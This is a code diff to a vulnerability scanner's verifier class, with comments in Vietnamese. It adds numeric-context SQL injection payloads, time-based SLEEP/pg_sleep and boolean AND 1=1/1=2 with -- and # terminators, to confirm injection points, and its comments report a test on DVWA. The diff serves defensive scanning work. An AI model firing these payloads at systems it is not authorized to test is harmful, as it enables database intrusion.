@@ -855,9 +855,19 @@ class Verifier:
         (filter đó chặn SLEEP có chủ đích — xem ghi chú trong payloads.py).
         """
         benign = ip.params.get(ip.param, "")
+        n = int(self.time_delay)
+        # Hai HỌ ngữ cảnh tiêm, không chỉ một. Bản cũ chỉ có biến thể mở đầu bằng dấu
+        # nháy `'`, nên bỏ sót mọi điểm tiêm DẠNG SỐ — tham số nằm trong truy vấn không
+        # có dấu nháy bao quanh (`... WHERE id = $x`). Đo 27/12 trên chính DVWA mức
+        # medium: `1' AND SLEEP(2)-- ` không trễ (0,010s) vì medium thoát dấu nháy,
+        # nhưng `1 AND SLEEP(2)` trễ đúng 2,01s → SQLi THẬT bị bỏ sót chỉ vì thiếu biến
+        # thể số. Xem lỗi #59. Dấu `#` là biến thể chú thích thứ hai của MySQL.
         candidates = (
-            f"{benign}' AND SLEEP({int(self.time_delay)})-- ",
-            f"{benign}' AND pg_sleep({int(self.time_delay)})-- ",
+            f"{benign}' AND SLEEP({n})-- ",
+            f"{benign}' AND pg_sleep({n})-- ",
+            f"{benign} AND SLEEP({n})-- ",       # dạng số, chú thích --
+            f"{benign} AND SLEEP({n})#",         # dạng số, chú thích #
+            f"{benign} AND pg_sleep({n})-- ",
         )
 
         def _do(value: str) -> float:
@@ -923,28 +933,33 @@ class Verifier:
         return None
 
     def _verify_sqli_boolean(self, ip: InjectionPoint) -> dict | None:
-        true_values: list[str] = []
-        false_values: list[str] = []
-        for _ in range(self.boolean_repetitions):
-            true_response = self._request(
-                ip, f"{ip.params.get(ip.param, '')}' AND 1=1-- "
-            )
-            false_response = self._request(
-                ip, f"{ip.params.get(ip.param, '')}' AND 1=2-- "
-            )
-            true_values.append(_body(true_response))
-            false_values.append(_body(false_response))
+        benign = ip.params.get(ip.param, "")
+        # Cùng lý do với oracle time-based (#59): thử cả họ NHÁY lẫn họ SỐ. Điểm tiêm
+        # dạng số (`... WHERE id = $x`) không có dấu nháy bao quanh nên biến thể `'`
+        # không bao giờ ăn. Mỗi phần tử là cặp (payload đúng, payload sai).
+        families = (
+            (f"{benign}' AND 1=1-- ", f"{benign}' AND 1=2-- "),
+            (f"{benign} AND 1=1-- ", f"{benign} AND 1=2-- "),
+            (f"{benign} AND 1=1#", f"{benign} AND 1=2#"),
+        )
+        for true_payload, false_payload in families:
+            true_values: list[str] = []
+            false_values: list[str] = []
+            for _ in range(self.boolean_repetitions):
+                true_values.append(_body(self._request(ip, true_payload)))
+                false_values.append(_body(self._request(ip, false_payload)))
 
-        differences = [_similarity(t, f) for t, f in zip(true_values, false_values)]
-        stable_difference = all(value < 0.90 for value in differences)
-        stable_true = all(_similarity(true_values[0], value) >= 0.90 for value in true_values[1:])
-        if stable_difference and stable_true:
-            return {
-                "method": "boolean-differential",
-                "oracle": "stable-true-false-response-difference",
-                "repetitions": self.boolean_repetitions,
-                "similarity_true_false": differences,
-            }
+            differences = [_similarity(t, f) for t, f in zip(true_values, false_values)]
+            stable_difference = all(value < 0.90 for value in differences)
+            stable_true = all(_similarity(true_values[0], value) >= 0.90 for value in true_values[1:])
+            if stable_difference and stable_true:
+                return {
+                    "method": "boolean-differential",
+                    "oracle": "stable-true-false-response-difference",
+                    "repetitions": self.boolean_repetitions,
+                    "similarity_true_false": differences,
+                    "true_payload": true_payload,
+                }
         return None
 
     def _prime_browser_cookies(self, driver, url: str) -> None:
